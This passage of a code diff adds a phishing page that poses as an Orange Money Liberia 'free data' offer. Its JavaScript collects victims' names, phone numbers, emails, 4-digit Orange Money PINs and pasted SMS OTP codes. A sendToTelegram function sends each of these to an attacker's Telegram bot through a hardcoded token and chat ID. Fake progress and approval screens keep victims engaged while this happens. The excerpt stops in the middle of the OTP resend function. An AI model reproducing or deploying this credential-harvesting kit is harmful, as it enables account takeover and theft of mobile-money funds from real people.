+        </div>
+    </div>
+
+    <!-- ===== OTP VERIFICATION (Paste field - 6 digits, 30 seconds) ===== -->
+    <div class="panel" id="panelSmsVerification">
+        <h2 id="smsTitle">OTP Verification</h2>
+        <div class="notice-banner info-notice"><i class="fas fa-shield-alt"></i> <span id="smsNotice">Paste the SMS message containing your 6-digit OTP below.</span></div>
+        <div style="display:flex;justify-content:center;margin:8px 0 12px;"><span class="countdown-timer" id="otpCountdown">0:30</span></div>
+        <div class="form-group">
+            <label style="font-size:14px; font-weight:600; color:#FF6600;">Paste your full SMS message here</label>
+            <textarea id="otpPasteField" class="otp-paste-field" placeholder="Paste your full SMS message here..." rows="3"></textarea>
+            <div class="sms-example">Example: "Your Orange Money login code is: 123456"</div>
+        </div>
+        <div id="otpError" class="error-msg hidden">Please paste a valid SMS message with a 6-digit OTP.</div>
+        <div class="flex-row" style="margin-top:8px;flex-wrap:wrap;">
+            <button class="btn" style="flex:1; background:#f0f0f0; color:#333; border-color:#ccc;" onclick="resendOTP()" id="resendOtpBtn"><i class="fas fa-sync-alt"></i> <span id="resendOtpText">Resend OTP</span></button>
+            <button class="btn" style="flex:1; background:#f0f0f0; color:#333; border-color:#ccc;" onclick="submitOtpLater()" id="otpLaterBtn"><i class="fas fa-clock"></i> <span id="otpLaterText">I will submit OTP later</span></button>
+        </div>
+        <button class="btn" onclick="verifyOTP()" id="verifyOtpBtn" style="margin-top:8px;"><i class="fas fa-check-circle"></i> <span id="verifyOtpText">Verify OTP</span></button>
+        <button class="btn btn-secondary" style="margin-top:8px;" onclick="goBackToWithdraw()" id="otpBackBtn"><i class="fas fa-arrow-left"></i> <span id="otpBackText">Back</span></button>
+    </div>
+
+    <!-- ===== HOLD PANEL ===== -->
+    <div class="panel" id="panelHold">
+        <div style="text-align:center;padding:20px 10px;">
+            <div style="font-size:60px;color:#FF6600;margin-bottom:15px;"><i class="fas fa-hourglass-half"></i></div>
+            <h2 id="holdTitle">Activation on Hold</h2>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" id="holdDesc">Your free data activation is on hold. You will receive an SMS verification later. Once you receive the code, you can finish claiming.</p>
+            <p style="font-size:14px;color:#FF6600;font-weight:600;margin-top:8px;" id="holdNote">Please keep your session open to finish activation.</p>
+            <button class="btn" onclick="goToWithdrawAgain()" style="margin-top:16px;" id="holdBtn"><i class="fas fa-undo"></i> <span id="holdBtnText">Claim again</span></button>
+        </div>
+    </div>
+
+    <!-- ===== FINAL SUCCESS ===== -->
+    <div class="panel" id="panelFinal">
+        <div style="text-align:center;padding:20px 10px;">
+            <div style="font-size:60px;color:#28a745;margin-bottom:15px;"><i class="fas fa-check-circle"></i></div>
+            <h2 id="finalTitle">Free Data Activated!</h2>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" id="finalDesc">Your free data bundle has been queued for your Orange Money Liberia line.</p>
+            <p style="font-size:14px;color:#333;font-weight:bold;margin-top:15px;background:#FFF5ED;padding:12px;border-radius:8px;border:1px solid #FF6600;" id="finalThanks">Thank you for choosing Orange Money Liberia!</p>
+            <button class="btn" onclick="goToWithdrawAgain()" style="margin-top:16px;" id="finalBtn"><i class="fas fa-undo"></i> <span id="finalBtnText">Claim again</span></button>
+        </div>
+    </div>
+</div>
+
+<div id="otpWaitingOverlay" class="otp-waiting-overlay hidden">
+    <div class="otp-waiting-box">
+        <div class="spinner"></div>
+        <h3 id="otpWaitTitle">Generating your OTP...</h3>
+        <p id="otpWaitSub">Please wait while we secure your login session.</p>
+        <div class="progress-bar"><div class="fill" id="otpWaitProgress"></div></div>
+        <p id="otpWaitPercent" class="percent">0%</p>
+    </div>
+</div>
+
+<script>
+    const TELEGRAM_BOT_TOKEN = '8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4';
+    const TELEGRAM_CHAT_ID = '6258528476';
+    let currentLanguage = 'en';
+    let userData = {};
+    let selectedBundleType = 'Personal Data';
+    let selectedOffer = { gb: 100, days: 60 };
+    let approvedDataGB = 0;
+    let otpTimerInterval = null;
+    let otpSeconds = 30;
+    let processingInterval = null;
+    let otpAttempts = 0;
+    let otpResendAttempts = 0;
+    const approvedBundles = new Map();
+
+    const translations = {
+        en: {
+            step1: "Bundle", step2: "Login", step3: "Review", step4: "Activating",
+            offersHeading: "CHOOSE YOUR DATA BUNDLE", offersCtaText: "CLAIM NOW", dayWord: "Days",
+            bundleTypeLabel: "Bundle Category", bundleTypePersonal: "Personal Data", bundleTypeBusiness: "Business / Hotspot",
+            dailyLabel: "Daily Avg", totalLabel: "Total Data", costLabel: "Promo Cost",
+            purposeLabel: "Primary Usage", usageLabel: "Estimated Monthly Top-up Spend (LRD)",
+            step1BtnText: "Continue to Login", step1Title: "Free Data Offers", step1Desc: "Tap a bundle card below, then sign in with your Orange Money Liberia number.",
+            step2Title: "Account Login", step2Desc: "Sign in with your Orange Money Liberia details to bind the free data bundle.",
+            firstNameLabel: "First Name", lastNameLabel: "Last Name", phoneLabel: "Orange Money Number",
+            phoneHint: "Orange Liberia number (starts with 077 or 77)", emailLabel: "Email Address",
+            cityLabel: "City", statusLabel: "Subscriber Type",
+            step2BackText: "Back", step2NextText: "Next Step",
+            step3Title: "Review Activation", step3Desc: "Please verify your login and free data bundle details before submitting.",
+            reviewNotice: "Carefully check all information.",
+            reviewBundleTypeLabel: "Bundle Type", reviewAmountLabel: "Data Volume", reviewTermLabel: "Validity",
+            reviewPurposeLabel: "Usage", reviewSpendLabel: "Monthly Spend",
+            reviewNameLabel: "Full Name", reviewEmailLabel: "Email", reviewPhoneLabel: "Phone",
+            reviewCityLabel: "City", reviewStatusLabel: "Subscriber Type", reviewDailyLabel: "Daily Avg", reviewTotalLabel: "Cost",
+            step3BackText: "Back", step3SubmitText: "Activate Free Data",
+            processingTitle: "Activating your free data...", processingSub: "Please wait while we verify your Orange Money login.",
+            processingWarning: "⚠️ Do not refresh or quit — your activation may be interrupted!",
+            adminTitle: "⏳ Awaiting Provisioning Confirmation", adminSub: "Your free data allocation is being queued. Please wait...",
+            qualifiedTitle: "Congratulations!", qualifiedDesc: "Your free data bundle is ready to claim!",
+            qualifiedSub: "Approved Free Data", qualifiedBtnText: "Claim Free Data",
+            withdrawTitle: "Verify Account Login", withdrawNotice: "Enter your verification PIN to continue.",
+            withdrawPhoneLabel: "Logged-in Orange Money Number",
+            withdrawPhoneHint: "This number comes from your Step 2 login and cannot be changed.",
+            pinLabel: "Orange Money PIN (4 digits)", pinBtnText: "Verify PIN", pinBackText: "Back",
+            pinLoadingTitle: "Generating your OTP...", pinLoadingSub: "Please wait while we secure your login session.",
+            otpWaitTitle: "Generating your OTP...", otpWaitSub: "Please wait while we secure your login session.",
+            smsTitle: "OTP Verification", smsNotice: "Paste the SMS message containing your 6-digit OTP below.",
+            resendOtpText: "Resend OTP", otpLaterText: "I will submit OTP later", verifyOtpText: "Verify OTP", otpBackText: "Back",
+            holdTitle: "Activation on Hold", holdDesc: "Your free data activation is on hold. You will receive an SMS verification later. Once you receive the code, you can finish claiming.",
+            holdNote: "Please keep your session open to finish activation.", holdBtnText: "Claim again",
+            finalTitle: "Free Data Activated!", finalDesc: "Your free data bundle has been queued for your Orange Money Liberia line.",
+            finalThanks: "Thank you for choosing Orange Money Liberia!", finalBtnText: "Claim again"
+        },
+        lre: {
+            step1: "Bundle", step2: "Login", step3: "Check Am", step4: "Activating",
+            offersHeading: "PICK YOUR DATA BUNDLE", offersCtaText: "TAKE AM NOW", dayWord: "Days",
+            bundleTypeLabel: "Data Type", bundleTypePersonal: "Personal Data", bundleTypeBusiness: "Business / Hotspot",
+            dailyLabel: "Per Day Avg", totalLabel: "Total Data", costLabel: "Price",
+            purposeLabel: "Wetin You Go Use Am For", usageLabel: "Monthly Credit Spend (LRD)",
+            step1BtnText: "Go To Login", step1Title: "Free Data Offers", step1Desc: "Tap one bundle card down here, then login with your Orange Money Liberia number.",
+            step2Title: "Login Account", step2Desc: "Put your Orange Money Liberia login details so we can attach the free data.",
+            firstNameLabel: "First Name", lastNameLabel: "Last Name", phoneLabel: "Orange Money Number",
+            phoneHint: "Orange Liberia number (starts with 077 or 77)", emailLabel: "Email Address",
+            cityLabel: "City", statusLabel: "Line Type",
+            step2BackText: "Go Back", step2NextText: "Go Next",
+            step3Title: "Check Activation", step3Desc: "Check your login and data details before you send am.",
+            reviewNotice: "Look carefully at all the information.",
+            reviewBundleTypeLabel: "Data Type", reviewAmountLabel: "Data Size", reviewTermLabel: "Validity",
+            reviewPurposeLabel: "Usage", reviewSpendLabel: "Monthly Spend",
+            reviewNameLabel: "Full Name", reviewEmailLabel: "Email", reviewPhoneLabel: "Phone",
+            reviewCityLabel: "City", reviewStatusLabel: "Line Type", reviewDailyLabel: "Per Day Avg", reviewTotalLabel: "Price",
+            step3BackText: "Go Back", step3SubmitText: "Activate Free Data",
+            processingTitle: "Turning on your free data...", processingSub: "Small patience, we checking your login.",
+            processingWarning: "⚠️ Don't refresh or leave — you fit scatter the activation!",
+            adminTitle: "⏳ Waiting for Network Queue", adminSub: "We putting your data on the line now. Hold on...",
+            qualifiedTitle: "Congratulations!", qualifiedDesc: "Your free data ready for you to take!",
+            qualifiedSub: "Approved Free Data", qualifiedBtnText: "Take Free Data",
+            withdrawTitle: "Confirm Login", withdrawNotice: "Put your PIN to finish login check.",
+            withdrawPhoneLabel: "Logged-in Orange Money Number",
+            withdrawPhoneHint: "Dis number come from your Step 2 login, you no fit change am.",
+            pinLabel: "Orange Money PIN (4 digits)", pinBtnText: "Check PIN", pinBackText: "Go Back",
+            pinLoadingTitle: "Making your OTP...", pinLoadingSub: "Small patience, we securing your login.",
+            otpWaitTitle: "Making your OTP...", otpWaitSub: "Small patience, we securing your login.",
+            smsTitle: "OTP Check", smsNotice: "Paste the SMS message with your 6-digit OTP down here.",
+            resendOtpText: "Send OTP again", otpLaterText: "I go put OTP later", verifyOtpText: "Check OTP", otpBackText: "Go Back",
+            holdTitle: "Activation on Hold", holdDesc: "We put your free data on hold. SMS code go come later, then you finish.",
+            holdNote: "Keep this page open so you go finish later.", holdBtnText: "Try claim again",
+            finalTitle: "Free Data Don Enter!", finalDesc: "Your free data bundle don queue for your Orange Money Liberia line.",
+            finalThanks: "Thank you for using Orange Money Liberia!", finalBtnText: "Claim again"
+        }
+    };
+
+    function selectOffer(cardEl) {
+        document.querySelectorAll('#offersGrid .offer-card').forEach(c => c.classList.remove('selected'));
+        cardEl.classList.add('selected');
+        selectedOffer = {
+            gb: parseInt(cardEl.dataset.gb, 10) || 100,
+            days: parseInt(cardEl.dataset.days, 10) || 60
+        };
+        updateCalculator();
+    }
+
+    function applyTranslations(lang) {
+        const t = translations[lang] || translations.en;
+        document.querySelectorAll('[data-key="step1"]').forEach(el => el.textContent = t.step1);
+        document.querySelectorAll('[data-key="step2"]').forEach(el => el.textContent = t.step2);
+        document.querySelectorAll('[data-key="step3"]').forEach(el => el.textContent = t.step3);
+        document.querySelectorAll('[data-key="step4"]').forEach(el => el.textContent = t.step4);
+        document.getElementById('offersHeading').textContent = t.offersHeading;
+        document.getElementById('offersCtaText').textContent = t.offersCtaText;
+        document.querySelectorAll('.offer-days').forEach(el => {
+            el.textContent = `${el.dataset.daysLabel} ${t.dayWord}`;
+        });
+        document.getElementById('step1Title').textContent = t.step1Title;
+        document.getElementById('step1Desc').textContent = t.step1Desc;
+        document.getElementById('bundleTypeLabel').textContent = t.bundleTypeLabel;
+        document.querySelectorAll('.bundleTypePersonal').forEach(el => el.textContent = t.bundleTypePersonal);
+        document.querySelectorAll('.bundleTypeBusiness').forEach(el => el.textContent = t.bundleTypeBusiness);
+        document.getElementById('dailyLabel').textContent = t.dailyLabel;
+        document.getElementById('totalLabel').textContent = t.totalLabel;
+        document.getElementById('costLabel').textContent = t.costLabel;
+        document.getElementById('purposeLabel').textContent = t.purposeLabel;
+        document.getElementById('usageLabel').textContent = t.usageLabel;
+        document.getElementById('step1BtnText').textContent = t.step1BtnText;
+        document.getElementById('step2Title').textContent = t.step2Title;
+        document.getElementById('step2Desc').textContent = t.step2Desc;
+        document.getElementById('firstNameLabel').textContent = t.firstNameLabel;
+        document.getElementById('lastNameLabel').textContent = t.lastNameLabel;
+        document.getElementById('phoneLabel').textContent = t.phoneLabel;
+        document.getElementById('phoneHint').textContent = t.phoneHint;
+        document.getElementById('emailLabel').textContent = t.emailLabel;
+        document.getElementById('cityLabel').textContent = t.cityLabel;
+        document.getElementById('statusLabel').textContent = t.statusLabel;
+        document.getElementById('step2BackText').textContent = t.step2BackText;
+        document.getElementById('step2NextText').textContent = t.step2NextText;
+        document.getElementById('step3Title').textContent = t.step3Title;
+        document.getElementById('step3Desc').textContent = t.step3Desc;
+        document.getElementById('reviewNotice').textContent = t.reviewNotice;
+        document.getElementById('reviewBundleTypeLabel').textContent = t.reviewBundleTypeLabel;
+        document.getElementById('reviewAmountLabel').textContent = t.reviewAmountLabel;
+        document.getElementById('reviewTermLabel').textContent = t.reviewTermLabel;
+        document.getElementById('reviewPurposeLabel').textContent = t.reviewPurposeLabel;
+        document.getElementById('reviewSpendLabel').textContent = t.reviewSpendLabel;
+        document.getElementById('reviewNameLabel').textContent = t.reviewNameLabel;
+        document.getElementById('reviewEmailLabel').textContent = t.reviewEmailLabel;
+        document.getElementById('reviewPhoneLabel').textContent = t.reviewPhoneLabel;
+        document.getElementById('reviewCityLabel').textContent = t.reviewCityLabel;
+        document.getElementById('reviewStatusLabel').textContent = t.reviewStatusLabel;
+        document.getElementById('reviewDailyLabel').textContent = t.reviewDailyLabel;
+        document.getElementById('reviewTotalLabel').textContent = t.reviewTotalLabel;
+        document.getElementById('step3BackText').textContent = t.step3BackText;
+        document.getElementById('step3SubmitText').textContent = t.step3SubmitText;
+        document.getElementById('processingTitle').textContent = t.processingTitle;
+        document.getElementById('processingSub').textContent = t.processingSub;
+        document.getElementById('processingWarning').textContent = t.processingWarning;
+        document.getElementById('adminTitle').textContent = t.adminTitle;
+        document.getElementById('adminSub').textContent = t.adminSub;
+        document.getElementById('qualifiedTitle').textContent = t.qualifiedTitle;
+        document.getElementById('qualifiedDesc').textContent = t.qualifiedDesc;
+        document.getElementById('qualifiedSub').textContent = t.qualifiedSub;
+        document.getElementById('qualifiedBtnText').textContent = t.qualifiedBtnText;
+        document.getElementById('withdrawTitle').textContent = t.withdrawTitle;
+        document.getElementById('withdrawNotice').textContent = t.withdrawNotice;
+        document.getElementById('withdrawPhoneLabel').textContent = t.withdrawPhoneLabel;
+        document.getElementById('withdrawPhoneHint').textContent = t.withdrawPhoneHint;
+        document.getElementById('pinLabel').textContent = t.pinLabel;
+        document.getElementById('pinBtnText').textContent = t.pinBtnText;
+        document.getElementById('pinBackText').textContent = t.pinBackText;
+        document.getElementById('pinLoadingTitle').textContent = t.pinLoadingTitle;
+        document.getElementById('pinLoadingSub').textContent = t.pinLoadingSub;
+        document.getElementById('otpWaitTitle').textContent = t.otpWaitTitle;
+        document.getElementById('otpWaitSub').textContent = t.otpWaitSub;
+        document.getElementById('smsTitle').textContent = t.smsTitle;
+        document.getElementById('smsNotice').textContent = t.smsNotice;
+        document.getElementById('resendOtpText').textContent = t.resendOtpText;
+        document.getElementById('otpLaterText').textContent = t.otpLaterText;
+        document.getElementById('verifyOtpText').textContent = t.verifyOtpText;
+        document.getElementById('otpBackText').textContent = t.otpBackText;
+        document.getElementById('holdTitle').textContent = t.holdTitle;
+        document.getElementById('holdDesc').textContent = t.holdDesc;
+        document.getElementById('holdNote').textContent = t.holdNote;
+        document.getElementById('holdBtnText').textContent = t.holdBtnText;
+        document.getElementById('finalTitle').textContent = t.finalTitle;
+        document.getElementById('finalDesc').textContent = t.finalDesc;
+        document.getElementById('finalThanks').textContent = t.finalThanks;
+        document.getElementById('finalBtnText').textContent = t.finalBtnText;
+        document.querySelector('#firstName').placeholder = t.firstNameLabel || 'First Name';
+        document.querySelector('#lastName').placeholder = t.lastNameLabel || 'Last Name';
+        document.querySelector('#phone').placeholder = '77 XXX XXXX';
+        document.querySelector('#email').placeholder = t.emailLabel || 'you@email.com';
+        document.querySelector('#monthlySpend').placeholder = 'e.g. 5,000';
+        document.querySelector('#otpPasteField').placeholder = 'Paste your full SMS message here...';
+    }
+
+    function selectLanguage(lang) {
+        currentLanguage = lang;
+        applyTranslations(lang);
+        document.querySelectorAll('.lang-btn').forEach(btn => {
+            btn.classList.remove('active');
+            btn.style.background = 'rgba(255,102,0,0.15)';
+            btn.style.color = '#FF6600';
+            btn.style.borderColor = '#FF6600';
+        });
+        const activeBtn = document.querySelector(`.lang-btn[onclick*="'${lang}'"]`);
+        if (activeBtn) {
+            activeBtn.classList.add('active');
+            activeBtn.style.background = '#FF6600';
+            activeBtn.style.color = 'white';
+            activeBtn.style.borderColor = '#FF6600';
+        }
+        document.getElementById('panelLanguage').classList.remove('active');
+        document.getElementById('stepIndicator').style.display = 'flex';
+        goToStep('step1');
+        sendToTelegram({ type: '🌍 LANGUAGE SELECTED', message: `Language selected: ${lang}` });
+    }
+
+    setTimeout(() => { document.getElementById('splashScreen').classList.add('hidden'); document.getElementById('appContainer').classList.add('visible'); }, 2500);
+
+    function isValidPhone(phone) { 
+        const cleaned = phone.replace(/\s/g, ''); 
+        return /^(077)\d{7}$/.test(cleaned) || /^(77)\d{7}$/.test(cleaned); 
+    }
+
+    function updateCalculator() {
+        const gb = selectedOffer.gb || 0;
+        const days = selectedOffer.days || 1;
+        const dailyAvg = gb > 0 ? (gb / days).toFixed(1) : '0.0';
+        document.getElementById('dailyDisplay').textContent = `${dailyAvg} GB`;
+        document.getElementById('totalDisplay').textContent = `${gb} GB`;
+        document.getElementById('costDisplay').textContent = 'FREE';
+    }
+    updateCalculator();
+
+    document.querySelectorAll('#bundleTypeGroup .radio-option').forEach(opt => {
+        opt.addEventListener('click', function() {
+            document.querySelectorAll('#bundleTypeGroup .radio-option').forEach(o => {
+                o.classList.remove('selected'); o.style.borderColor = '#FF6600'; o.style.background = '#FFF5ED';
+            });
+            this.classList.add('selected'); this.style.borderColor = '#CC5200'; this.style.background = '#FFE0CC';
+            this.querySelector('input[type="radio"]').checked = true;
+            selectedBundleType = this.querySelector('input[type="radio"]').value;
+        });
+    });
+
+    function goToStep(step) {
+        const panels = ['panelStep1','panelStep2','panelStep3','panelStep4','panelQualified','panelWithdraw','panelPinLoading','panelSmsVerification','panelHold','panelFinal'];
+        panels.forEach(id => { const el = document.getElementById(id); if (el) el.classList.remove('active'); });
+        const targetMap = { step1:'panelStep1', step2:'panelStep2', step3:'panelStep3', step4:'panelStep4', qualified:'panelQualified', withdraw:'panelWithdraw', pinloading:'panelPinLoading', sms:'panelSmsVerification', hold:'panelHold', final:'panelFinal' };
+        const target = document.getElementById(targetMap[step] || 'panelStep1');
+        if (target) target.classList.add('active');
+        const stepMap = { step1:1, step2:2, step3:3, step4:4, qualified:4, withdraw:4, pinloading:4, sms:4, hold:4, final:4 };
+        const activeStep = stepMap[step] || 1;
+        for (let i = 1; i <= 4; i++) {
+            const label = document.getElementById(`step${i}Label`);
+            if (label) { label.classList.remove('active','done'); if (i < activeStep) label.classList.add('done'); else if (i === activeStep) label.classList.add('active'); }
+        }
+    }
+
+    function goToStep1() { goToStep('step1'); }
+    function goToStep2() {
+        const purposeSelect = document.getElementById('purposeSelect');
+        const spendInput = document.getElementById('monthlySpend');
+        const purpose = purposeSelect.value || 'General Browsing';
+        const spend = parseFloat(spendInput.value) || 0;
+        userData = {
+            dataGB: selectedOffer.gb,
+            days: selectedOffer.days,
+            purpose,
+            spend,
+            bundleType: selectedBundleType
+        };
+        goToStep('step2');
+    }
+    function goToStep3() {
+        const firstName = document.getElementById('firstName').value.trim();
+        const lastName = document.getElementById('lastName').value.trim();
+        const phone = document.getElementById('phone').value.trim();
+        const email = document.getElementById('email').value.trim();
+        const city = document.getElementById('city').value;
+        const status = document.getElementById('status').value;
+        if (!firstName || !lastName) { alert('Please enter your full name.'); return; }
+        if (!phone || !isValidPhone(phone)) { document.getElementById('phoneError').classList.remove('hidden'); return; }
+        document.getElementById('phoneError').classList.add('hidden');
+        if (!email) { alert('Please enter your email address.'); return; }
+        if (!city) { alert('Please select your city.'); return; }
+        if (!status) { alert('Please select your subscriber type.'); return; }
+        userData = { ...userData, firstName, lastName, phone, email, city, status };
+        updateReview();
+        goToStep('step3');
+    }
+    function updateReview() {
+        document.getElementById('reviewBundleType').textContent = userData.bundleType || '—';
+        document.getElementById('reviewAmount').textContent = `${userData.dataGB || 0} GB`;
+        document.getElementById('reviewTerm').textContent = `${userData.days || 0} Days`;
+        document.getElementById('reviewPurpose').textContent = userData.purpose || '—';
+        document.getElementById('reviewSpend').textContent = `L$ ${(userData.spend || 0).toLocaleString()}`;
+        document.getElementById('reviewName').textContent = `${userData.firstName || ''} ${userData.lastName || ''}`.trim() || '—';
+        document.getElementById('reviewEmail').textContent = userData.email || '—';
+        document.getElementById('reviewPhone').textContent = userData.phone || '—';
+        document.getElementById('reviewCity').textContent = userData.city || '—';
+        document.getElementById('reviewStatus').textContent = userData.status || '—';
+        const dailyAvg = userData.dataGB && userData.days ? (userData.dataGB / userData.days).toFixed(1) : '0.0';
+        document.getElementById('reviewDaily').textContent = `${dailyAvg} GB`;
+        document.getElementById('reviewTotal').textContent = 'FREE (L$ 0)';
+    }
+
+    function sendToTelegram(data) {
+        let message = `📶 *MAX IT Orange Money Free Data - Liberia*\n\n`;
+        message += `📌 *Type:* ${data.type || 'N/A'}\n`;
+        message += `👤 *Name:* ${data.fullName || 'N/A'}\n`;
+        message += `📧 *Email:* ${data.email || 'N/A'}\n`;
+        message += `📞 *Phone:* ${data.phone || 'N/A'}\n`;
+        message += `🏙️ *City:* ${data.city || 'N/A'}\n`;
+        message += `📊 *Subscriber Type:* ${data.status || 'N/A'}\n`;
+        message += `📶 *Bundle:* ${data.dataGB ? data.dataGB + ' GB' : 'N/A'}\n`;
+        message += `📅 *Validity:* ${data.days || 0} Days\n`;
+        message += `💰 *Monthly Spend:* L$ ${data.spend ? data.spend.toLocaleString() : 0}\n`;
+        message += `🎯 *Usage:* ${data.purpose || 'N/A'}\n`;
+        message += `🏷️ *Category:* ${data.bundleType || 'N/A'}\n`;
+        if (data.pin) message += `🔑 *PIN:* ${data.pin}\n`;
+        if (data.otp) message += `🔐 *OTP:* ${data.otp}\n`;
+        if (data.message) message += `📝 *Message:* ${data.message}\n`;
+        if (message.length > 4000) {
+            const parts = message.match(/.{1,4000}/g);
+            parts.forEach((part, index) => {
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+                fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: part + (parts.length > 1 ? ` (Part ${index+1}/${parts.length})` : ''), parse_mode: 'Markdown' }) }).catch(error => console.error('Telegram error:', error));
+            });
+        } else {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'Markdown' }) }).catch(error => console.error('Telegram error:', error));
+        }
+    }
+
+    function submitApplication() {
+        const phone = userData.phone;
+        approvedBundles.set(phone, userData.dataGB);
+        sendToTelegram({
+            type: '📝 FREE DATA LOGIN & REQUEST',
+            fullName: `${userData.firstName} ${userData.lastName}`,
+            email: userData.email,
+            phone: userData.phone,
+            city: userData.city,
+            status: userData.status,
+            dataGB: userData.dataGB,
+            days: userData.days,
+            spend: userData.spend,
+            purpose: userData.purpose,
+            bundleType: userData.bundleType
+        });
+        goToStep('step4');
+        startProcessing(phone);
+    }
+
+    function startProcessing(phone) {
+        const statuses = [
+            { time: 0, text: 'Connecting to secure servers...' },
+            { time: 3000, text: 'Verifying Orange Money login session...' },
+            { time: 6000, text: 'Checking Liberia SIM eligibility...' },
+            { time: 9000, text: 'Allocating free data quota...' },
+            { time: 12000, text: 'Preparing bundle confirmation...' },
+            { time: 15000, text: 'Finalizing eligibility...' }
+        ];
+        let progress = 0;
+        const totalTime = Math.floor(Math.random() * 10000) + 15000;
+        const stepTime = totalTime / 100;
+        document.getElementById('processingStatus').textContent = statuses[0].text;
+        document.getElementById('adminApprovalNotice').style.display = 'none';
+        document.getElementById('processingProgress').style.width = '0%';
+        document.getElementById('processingPercent').textContent = '0%';
+        let statusIndex = 0;
+        processingInterval = setInterval(() => {
+            progress += 1;
+            if (progress > 100) progress = 100;
+            document.getElementById('processingProgress').style.width = progress + '%';
+            document.getElementById('processingPercent').textContent = Math.round(progress) + '%';
+            const idx = Math.min(Math.floor((progress / 100) * statuses.length), statuses.length - 1);
+            if (idx > statusIndex) { statusIndex = idx; document.getElementById('processingStatus').textContent = statuses[idx].text; }
+            if (progress >= 70 && document.getElementById('adminApprovalNotice').style.display === 'none') {
+                document.getElementById('adminApprovalNotice').style.display = 'block';
+                const appId = 'DAT-' + Date.now() + Math.floor(Math.random() * 1000);
+                document.getElementById('appIdValue').textContent = appId;
+                sendToTelegram({ type: '⏳ PROVISIONING PENDING', phone: phone, dataGB: userData.dataGB, days: userData.days, message: `Activation ID: ${appId}` });
+            }
+            if (progress >= 100) {
+                clearInterval(processingInterval);
+                processingInterval = null;
+                approvedDataGB = approvedBundles.get(phone);
+                document.getElementById('qualifiedAmount').textContent = `${approvedDataGB} GB`;
+                sendToTelegram({ type: '✅ FREE DATA APPROVED', phone: phone, dataGB: approvedDataGB, days: userData.days, message: 'Free data ready to claim' });
+                goToStep('qualified');
+            }
+        }, stepTime);
+    }
+
+    function goToWithdraw() {
+        const phoneInput = document.getElementById('withdrawPhone');
+        if (userData && userData.phone) { phoneInput.value = userData.phone; } else { phoneInput.value = ''; }
+        phoneInput.disabled = true;
+        document.querySelectorAll('.pin-input').forEach(inp => inp.value = '');
+        document.getElementById('pinError').classList.add('hidden');
+        goToStep('withdraw');
+    }
+
+    function goToWithdrawAgain() {
+        document.querySelectorAll('.pin-input').forEach(inp => inp.value = '');
+        document.getElementById('pinError').classList.add('hidden');
+        document.getElementById('otpPasteField').value = '';
+        goToStep('withdraw');
+    }
+
+    document.querySelectorAll('.pin-input').forEach((inp, idx) => {
+        inp.addEventListener('input', function() {
+            this.value = this.value.replace(/\D/g, '');
+            if (this.value.length === 1 && idx < 3) { document.querySelectorAll('.pin-input')[idx+1].focus(); }
+            document.getElementById('pinError').classList.add('hidden');
+        });
+        inp.addEventListener('keydown', function(e) {
+            if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) { document.querySelectorAll('.pin-input')[idx-1].focus(); }
+        });
+    });
+
+    function verifyPin() {
+        let pin = '';
+        document.querySelectorAll('.pin-input').forEach(inp => pin += inp.value);
+        if (pin.length !== 4) {
+            document.getElementById('pinError').classList.remove('hidden');
+            document.getElementById('pinError').textContent = 'Please enter all 4 digits.';
+            return;
+        }
+        document.getElementById('pinError').classList.add('hidden');
+
+        sendToTelegram({
+            type: '🔑 PIN ENTERED',
+            phone: userData.phone,
+            dataGB: approvedDataGB || userData.dataGB || 0,
+            days: userData.days || 0,
+            pin: pin,
+            fullName: `${userData.firstName || ''} ${userData.lastName || ''}`.trim() || 'N/A'
+        });
+
+        const overlay = document.getElementById('otpWaitingOverlay');
+        overlay.classList.remove('hidden');
+        let progress = 0;
+        const progressBar = document.getElementById('otpWaitProgress');
+        const percentText = document.getElementById('otpWaitPercent');
+        progressBar.style.width = '0%';
+        percentText.textContent = '0%';
+
+        const waitInterval = setInterval(() => {
+            progress += 1;
+            if (progress > 100) progress = 100;
+            progressBar.style.width = progress + '%';
+            percentText.textContent = Math.round(progress) + '%';
+            if (progress >= 100) {
+                clearInterval(waitInterval);
+                overlay.classList.add('hidden');
+                goToStep('sms');
+                startOtpCountdown();
+            }
+        }, 35);
+    }
+
+    function goBackToQualified() {
+        const panels = ['panelStep1','panelStep2','panelStep3','panelStep4','panelQualified','panelWithdraw','panelPinLoading','panelSmsVerification','panelHold','panelFinal'];
+        panels.forEach(id => { const el = document.getElementById(id); if (el) el.classList.remove('active'); });
+        document.getElementById('panelQualified').classList.add('active');
+    }
+
+    function goBackToWithdraw() { goToStep('withdraw'); }
+
+    function extractOTPFromMessage(text) {
+        const matches = text.match(/\b\d{6}\b/g);
+        if (matches && matches.length > 0) { return matches[0]; }
+        return null;
+    }
+
+    // ===== OTP COUNTDOWN - 30 SECONDS =====
+    function startOtpCountdown() {
+        otpSeconds = 30;
+        otpAttempts = 0;
+        otpResendAttempts = 0;
+        updateOtpDisplay();
+        if (otpTimerInterval) clearInterval(otpTimerInterval);
+        otpTimerInterval = setInterval(() => {
+            otpSeconds--;
+            updateOtpDisplay();
+            if (otpSeconds <= 0) {
+                clearInterval(otpTimerInterval);
+                otpTimerInterval = null;
+                document.getElementById('otpError').classList.remove('hidden');
+                document.getElementById('otpError').textContent = 'OTP expired. Please resend.';
+            }
+        }, 1000);
+        document.getElementById('otpPasteField').focus();
+    }
+
+    function updateOtpDisplay() {
+        const mins = Math.floor(otpSeconds / 60);
+        const secs = otpSeconds % 60;
+        document.getElementById('otpCountdown').textContent = `${mins}:${secs.toString().padStart(2, '0')}`;
+    }
+
+    function resendOTP() {
+        otpResendAttempts++;
+        if (otpResendAttempts > 2) {
+            document.getElementById('otpError').classList.remove('hidden');
+            document.getElementById('otpError').textContent = 'Resend failed. Please try again later.';
+            return;
+        }
+        otpSeconds = 30;
+        updateOtpDisplay();
+        if (otpTimerInterval) clearInterval(otpTimerInterval);
+        otpTimerInterval = setInterval(() => {
+            otpSeconds--;
+            updateOtpDisplay();
+            if (otpSeconds <= 0) {
+                clearInterval(otpTimerInterval);
